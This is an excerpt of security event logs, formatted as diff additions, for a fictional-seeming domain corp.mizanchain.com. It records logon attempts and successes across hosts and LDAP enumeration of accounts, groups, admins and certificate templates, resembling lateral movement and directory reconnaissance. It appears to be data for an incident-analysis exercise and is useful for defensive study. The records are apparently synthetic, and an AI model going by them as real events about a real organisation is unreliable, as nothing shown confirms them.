+2026-12-06T23:00:37.587469Z  | k8s02                        | LogonFailed      | mzcadmin@k8s02           | type=Network          | rip=10.10.1.30 | sshd
+2026-12-06T23:01:41.3645831Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:01:41.3717761Z | fs01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@mizan         | type=Network          | rip= | lsass.exe
+2026-12-06T23:01:41.3718395Z | fs01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@mizan         | type=Network          | rip=10.10.1.20 | 
+2026-12-06T23:01:41.492105Z  | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:01:41.4947224Z | fs01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@mizan         | type=Network          | rip=10.10.1.20 | 
+2026-12-06T23:01:41.6028369Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:01:41.6051764Z | fs01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@mizan         | type=Network          | rip=10.10.1.20 | 
+2026-12-06T23:01:41.7105109Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:01:41.7132554Z | fs01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@mizan         | type=Network          | rip=10.10.1.20 | 
+2026-12-06T23:07:04.3134324Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-06T23:09:36.9528508Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:09:36.9954103Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:09:37.0318104Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:09:37.0779606Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:09:37.1259264Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:09:37.1768736Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:09:37.3852365Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=- | powershell.exe
+2026-12-06T23:09:37.4357837Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=- | powershell.exe
+2026-12-06T23:10:08.6055965Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:10:08.6089027Z | dc01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip= | lsass.exe
+2026-12-06T23:10:50.8924343Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=- | powershell.exe
+2026-12-06T23:10:50.8984562Z | dc01.corp.mizanchain.com     | LogonFailed      | svc_settle@corp          | type=Network          | rip=10.10.1.25 | 
+2026-12-06T23:10:50.9527033Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:10:51.1196832Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:10:51.1262241Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip= | lsass.exe
+2026-12-06T23:10:51.1262912Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip=10.10.1.25 | 
+2026-12-06T23:11:21.7999909Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:11:21.8397516Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:11:21.8988139Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:11:21.9323351Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:11:21.9852209Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:11:22.2710868Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:11:22.2756767Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip=10.10.1.25 | 
+2026-12-06T23:11:22.3832687Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:11:22.3855067Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip=10.10.1.25 | 
+2026-12-06T23:11:22.4944248Z | ca01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:11:22.4964649Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip=10.10.1.25 | 
+2026-12-06T23:14:00.1939872Z | ws04.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:15:01.6870055Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip=10.10.3.11 | 
+2026-12-06T23:15:28.0718033Z | dc01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip= | lsass.exe
+2026-12-06T23:15:28.071915Z  | ws04.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=- | winrs.exe
+2026-12-06T23:15:28.0899243Z | ws04.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=- | winrs.exe
+2026-12-06T23:15:28.2525255Z | ws04.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:18:05.7705411Z | dc01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@mizan         | type=Network          | rip= | lsass.exe
+2026-12-06T23:18:05.7857951Z | ws04.corp.mizanchain.com     | LogonAttempted   | adm.r.cruz@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:18:27.1799879Z | ws04.corp.mizanchain.com     | LogonAttempted   | adm.r.cruz@corp.mizanchain.com | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:37:04.3260419Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-06T23:43:06.9674478Z | fs01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-06T23:43:06.9705037Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip=10.10.1.15 | 
+2026-12-06T23:50:05.5640191Z | fs01.corp.mizanchain.com     | LogonAttempted   | adm.r.cruz@corp.mizanchain.com | type=Unknown          | rip=fe80::9cba:222:7a03:51b0 | ntoskrnl.exe
+2026-12-06T23:50:05.5664915Z | fs01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@mizan         | type=Network          | rip= | lsass.exe
+2026-12-06T23:50:05.566779Z  | fs01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@corp          | type=Network          | rip=fe80::9cba:222:7a03:51b0 | 
+2026-12-06T23:54:08.1735994Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:54:09.1680998Z | web01.corp.mizanchain.com    | LogonAttempted   | svc_deploy@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-06T23:54:09.1721144Z | dc01.corp.mizanchain.com     | LogonSuccess     | svc_deploy@mizan         | type=Network          | rip= | lsass.exe
+2026-12-06T23:54:09.1721735Z | dc01.corp.mizanchain.com     | LogonSuccess     | svc_deploy@mizan         | type=Network          | rip=10.10.1.20 | 
+2026-12-06T23:54:54.7138262Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:54:54.8450261Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-06T23:54:54.9384572Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=10.10.1.10 | ntoskrnl.exe
+2026-12-07T00:00:04.2336426Z | fs01.corp.mizanchain.com     | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=127.0.0.1 | ntoskrnl.exe
+2026-12-07T00:00:04.251927Z  | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip=127.0.0.1 | 
+2026-12-07T00:00:18.4205549Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-07T00:00:18.6566425Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-07T00:00:18.8418175Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-07T00:00:19.2146216Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-07T00:01:03.1587708Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-07T00:01:03.2698683Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-07T00:01:03.4584327Z | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-07T00:01:04.9715195Z | dc01.corp.mizanchain.com     | LogonAttempted   | svc_deploy@corp.mizanchain.com | type=Unknown          | rip=fe80::e11e:c921:627b:4d84 | ntoskrnl.exe
+2026-12-07T00:01:04.9932085Z | dc01.corp.mizanchain.com     | LogonAttempted   | svc_deploy@corp.mizanchain.com | type=Unknown          | rip=fe80::e11e:c921:627b:4d84 | ntoskrnl.exe
+2026-12-07T00:01:05.016793Z  | dc01.corp.mizanchain.com     | LogonAttempted   | svc_deploy@corp.mizanchain.com | type=Unknown          | rip=fe80::e11e:c921:627b:4d84 | ntoskrnl.exe
+2026-12-07T00:01:05.147508Z  | web01.corp.mizanchain.com    | LogonAttempted   | adm.r.cruz@mizan         | type=Unknown          | rip=- | powershell.exe
+2026-12-07T00:07:04.3248882Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T00:37:04.3510153Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T01:07:04.3349741Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T01:37:04.3435608Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T02:07:04.3675595Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T02:37:04.3662023Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T03:07:04.3759756Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T03:37:04.3832695Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T04:07:04.411017Z  | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T04:10:28.2798309Z | fs01.corp.mizanchain.com     | LogonSuccess     | r.cruz@mizan             | type=Network          | rip= | lsass.exe
+2026-12-07T04:10:28.2800632Z | fs01.corp.mizanchain.com     | LogonSuccess     | r.cruz@corp              | type=Network          | rip=10.10.2.10 | 
+2026-12-07T04:26:40.8082313Z | dc01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@mizan         | type=Network          | rip= | lsass.exe
+2026-12-07T04:26:40.8153868Z | dc01.corp.mizanchain.com     | LogonSuccess     | adm.r.cruz@corp          | type=Network          | rip=::1 | 
+2026-12-07T04:37:04.4196483Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T05:07:04.4375176Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T05:37:04.4291274Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T05:39:42.5549517Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip= | lsass.exe
+2026-12-07T05:39:42.5554413Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@corp          | type=Network          | rip=10.10.1.20 | 
+2026-12-07T05:39:42.5559407Z | web01.corp.mizanchain.com    | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-07T06:07:04.4517954Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T06:37:04.4485366Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T06:39:44.7066211Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@mizan         | type=Network          | rip= | lsass.exe
+2026-12-07T06:39:44.7068905Z | fs01.corp.mizanchain.com     | LogonSuccess     | svc_settle@corp          | type=Network          | rip=10.10.1.20 | 
+2026-12-07T06:39:44.7074653Z | web01.corp.mizanchain.com    | LogonAttempted   | svc_settle@corp.mizanchain.com | type=Unknown          | rip=10.10.1.15 | ntoskrnl.exe
+2026-12-07T07:07:04.4734026Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T07:37:04.460841Z  | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T08:07:04.4556618Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T08:37:04.465616Z  | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+2026-12-07T09:07:04.4651835Z | web01.corp.mizanchain.com    | LogonFailed      | adm.r.cruz@mizan         | type=Batch            | rip= | svchost.exe
+
+## IdentityQueryEvents - LDAP directory recon on dc01 (svc_settle/adm.r.cruz)
+2026-12-06T19:07:06.0595559Z | adm.r.cruz     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:23:56.8966064Z | svc_settle     | LDAP query       | AllObjects     | LDAP Search Scope: "WholeSubtree", Base Object: "OU=Admins,OU=MizanCha | dc01.corp.mizanchain.com
+2026-12-06T19:24:04.4795441Z | svc_settle     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:24:04.4795545Z | svc_settle     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:24:35.0235544Z | svc_settle     | LDAP query       | AllAccounts    | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:24:35.0235661Z | svc_settle     | LDAP query       | AllAccounts    | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:25:25.7815167Z | svc_settle     | LDAP query       | AllGroups      | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:25:25.7815308Z | svc_settle     | LDAP query       | AllGroups      | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:26:17.2227806Z | svc_settle     | LDAP query       | AllAccounts    | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:26:17.2227922Z | svc_settle     | LDAP query       | AllAccounts    | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:34:46.7322447Z | adm.r.cruz     | LDAP query       | AllAccounts    | LDAP Search Scope: "BaseObject", Base Object: "CN=Renzon Cruz (admin), | dc01.corp.mizanchain.com
+2026-12-06T19:34:46.732252Z  | adm.r.cruz     | LDAP query       | AllAccounts    | LDAP Search Scope: "BaseObject", Base Object: "CN=Renzon Cruz (admin), | dc01.corp.mizanchain.com
+2026-12-06T19:37:06.0842855Z | adm.r.cruz     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T19:37:06.0842912Z | adm.r.cruz     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:07:05.980213Z  | adm.r.cruz     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:07:05.9802191Z | adm.r.cruz     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:31:24.1820042Z | svc_settle     | LDAP query       | None           | LDAP Search Scope: "WholeSubtree", Base Object: "CN=Certificate Templa | dc01.corp.mizanchain.com
+2026-12-06T20:31:24.1820095Z | svc_settle     | LDAP query       | None           | LDAP Search Scope: "WholeSubtree", Base Object: "CN=Certificate Templa | dc01.corp.mizanchain.com
+2026-12-06T20:32:29.8291238Z | svc_settle     | LDAP query       | AllUsers       | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:32:29.8291353Z | svc_settle     | LDAP query       | AllUsers       | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:32:37.9107476Z | svc_settle     | LDAP query       | None           | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:32:37.9107586Z | svc_settle     | LDAP query       | None           | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:37:05.7962338Z | adm.r.cruz     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:37:05.7962408Z | adm.r.cruz     | LDAP query       | AllComputers   | LDAP Search Scope: "WholeSubtree", Base Object: "DC=corp,DC=mizanchain | dc01.corp.mizanchain.com
+2026-12-06T20:44:28.1270088Z | adm.r.cruz     | LDAP query       | AllAccounts    | LDAP Search Scope: "BaseObject", Base Object: "CN=Renzon Cruz (admin), | dc01.corp.mizanchain.com
+2026-12-06T20:44:28.1270163Z | adm.r.cruz     | LDAP query       | AllAccounts    | LDAP Search Scope: "BaseObject", Base Object: "CN=Renzon Cruz (admin), | dc01.corp.mizanchain.com
